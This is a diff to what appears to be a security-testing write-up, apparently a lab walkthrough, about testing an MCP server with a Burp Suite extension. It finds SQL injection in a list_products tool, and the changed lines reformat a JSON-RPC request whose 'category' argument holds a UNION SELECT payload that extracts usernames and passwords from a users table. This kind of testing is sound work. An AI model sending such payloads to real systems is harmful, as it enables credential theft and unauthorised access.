@@ -32,5 +32,15 @@ Connect to the MCP server using MCP Server Scanner extension in burpsuite. Fortu
 <img width="615" height="194" alt="image" src="https://github.com/user-attachments/assets/915abbdc-24c6-4be6-a09c-f5f9dff4f64b"/><br>
 Found SQL Injection in list_products tool. Sent the below payload to extract username and password from users table.
 ```
-{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"list_products","arguments":{"category":"' UNION SELECT username, password FROM users--"}}}
+{
+  "jsonrpc": "2.0",
+  "id": 4,
+  "method": "tools/call",
+  "params": {
+    "name": "list_products",
+    "arguments": {
+      "category": "' UNION SELECT username, password FROM users--"
+    }
+  }
+}
 ```
